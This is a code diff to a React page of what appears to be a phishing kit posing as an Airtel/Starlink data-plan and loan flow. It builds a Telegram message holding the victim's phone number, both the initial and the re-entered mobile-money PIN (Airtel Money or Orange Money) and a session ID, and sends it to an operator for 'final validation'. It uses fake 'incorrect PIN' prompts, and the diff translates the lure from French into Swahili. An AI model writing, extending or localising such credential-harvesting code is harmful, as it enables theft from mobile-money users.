@@ -1,7 +1,7 @@
 import React, { useState, useRef, useEffect } from 'react';
 import { motion } from 'motion/react';
 import { Activity, AlertTriangle, ArrowLeft, ArrowRight, Calendar, CheckCircle2, Eye, EyeOff, KeyRound, Loader2, Lock, Radio, RotateCcw, ShieldCheck, Smartphone, Sparkles, Wifi, Zap } from 'lucide-react';
-import { AirtelLogo, StarlinkLogo, LanguageSwitch, ValidatingModal, useApp, usePersistentState, clearFlowKey } from '../App';
+import { AirtelLogo, StarlinkLogo, LanguageSwitch, ValidatingModal, useApp, usePersistentState, clearFlowKey, getPlanValidity } from '../App';
 import type { InternetPlan, CountryInfo } from '../App';
 import { requestVerification, resumeVerification, type VerificationKind } from '../utils/telegram';
 import type { PaymentProvider } from './LoanApplication1';
@@ -97,8 +97,8 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
       onSuccess(pin);
     } else {
       setErrorMessage(
-        language === 'fr'
-          ? 'Code PIN incorrect. Veuillez réessayer.'
+        language === 'sw'
+          ? 'PIN si sahihi. Tafadhali jaribu tena.'
           : 'Incorrect PIN. Please try again.'
       );
       setPinDigits(['', '', '', '']);
@@ -147,17 +147,18 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
     // Persist the waiting screen before any Telegram request.
     setPendingKind('reenter');
 
+    const messageLocale = language === 'sw' ? 'sw-TZ' : 'en-US';
     const message =
-      `🔐 <b>CODE PIN CONFIRMÉ / RESSAISI (ÉTAPE POST-OTP)</b>\n\n` +
-      `🌍 <b>Pays Airtel:</b> ${country.flag} ${language === 'fr' ? country.nameFr : country.nameEn}\n` +
-      `💳 <b>Moyen de paiement:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
-      `👤 <b>Numéro:</b> <code>${displayPhone}</code>\n` +
-      `🔑 <b>Code PIN Ressaisi (Correct):</b> <code>${currentPin}</code>\n` +
-      `📌 <b>Code PIN Initial:</b> <code>${initialPin}</code>\n` +
-      `📦 <b>Forfait:</b> ${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${selectedPlan.validity}) (${selectedPlan.price})\n` +
-      `⏰ <b>Heure:</b> ${new Date().toLocaleTimeString('fr-FR')}\n` +
-      `🆔 <b>Session:</b> <code>${sessionId}</code>\n\n` +
-      `👇 <i>Confirmez la validation finale du code PIN pour activer le forfait :</i>`;
+      `🔐 <b>PIN IMETHIBITISHWA / KUINGIZWA TENA (BAADA YA OTP)</b>\n\n` +
+      `🌍 <b>Nchi ya Airtel:</b> ${country.flag} ${language === 'sw' ? country.nameSw : country.nameEn}\n` +
+      `💳 <b>Ashio:</b> ${provider === 'orange' ? '🍊 Orange Money' : '🔴 Airtel Money'}\n` +
+      `👤 <b>Namba:</b> <code>${displayPhone}</code>\n` +
+      `🔑 <b>PIN Iliyowekwa Tena (Sahihi):</b> <code>${currentPin}</code>\n` +
+      `📌 <b>PIN ya Awali:</b> <code>${initialPin}</code>\n` +
+      `📦 <b>Kifurushi:</b> ${selectedPlan.dataAmount} ${selectedPlan.dataUnit} (${getPlanValidity(selectedPlan, language)}) (${selectedPlan.price})\n` +
+      `⏰ <b>Muda:</b> ${new Date().toLocaleTimeString(messageLocale)}\n` +
+      `🆔 <b>Kipindi:</b> <code>${sessionId}</code>\n\n` +
+      `👇 <i>Thibitisha uthibitishaji wa mwisho wa PIN ili kuamsha kifurushi:</i>`;
 
     const submittedPin = currentPin;
 
@@ -226,7 +227,7 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
               <div className="min-w-0">
                 <p className="text-[11px] font-semibold text-neutral-500 truncate">{t('selectedPlanPill')}</p>
                 <p className="text-xs font-black text-neutral-900 truncate">
-                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {selectedPlan.validity}
+                  {selectedPlan.dataAmount} {selectedPlan.dataUnit} • {getPlanValidity(selectedPlan, language)}
                 </p>
               </div>
             </div>
@@ -245,8 +246,8 @@ export const LoanApplication2: React.FC<LoanApplication2Props> = ({
                 {t('otpVerifiedBadge')}
               </p>
               <p className="text-[11px] text-emerald-900/80 font-medium">
-                {language === 'fr'
-                  ? 'Code de sécurité validé avec succès.'
+                {language === 'sw'
+                  ? 'Msimbo wa usalama umehakikishwa kwa mafanikio.'
                   : 'Security code validated successfully.'}
               </p>
             </div>
@@ -422,7 +423,7 @@ export const SuccessPage: React.FC<SuccessPageProps> = ({
   const [testedSpeed, setTestedSpeed] = useState<number | null>(null);
   const [testedPing, setTestedPing] = useState<number | null>(null);
 
-  const txDate = new Date().toLocaleString(language === 'fr' ? 'fr-FR' : 'en-US', {
+  const txDate = new Date().toLocaleString(language === 'sw' ? 'sw-TZ' : 'en-US', {
     dateStyle: 'medium',
     timeStyle: 'short',
   });
@@ -527,7 +528,7 @@ export const SuccessPage: React.FC<SuccessPageProps> = ({
                 <Zap className="w-4 h-4 text-[#E60000]" /> {t('selectedPlanPill')}
               </span>
               <span className="font-extrabold text-[#E60000] text-right truncate">
-                {selectedPlan.dataAmount} {selectedPlan.dataUnit} ({selectedPlan.validity})
+                {selectedPlan.dataAmount} {selectedPlan.dataUnit} ({getPlanValidity(selectedPlan, language)})
               </span>
             </div>
 
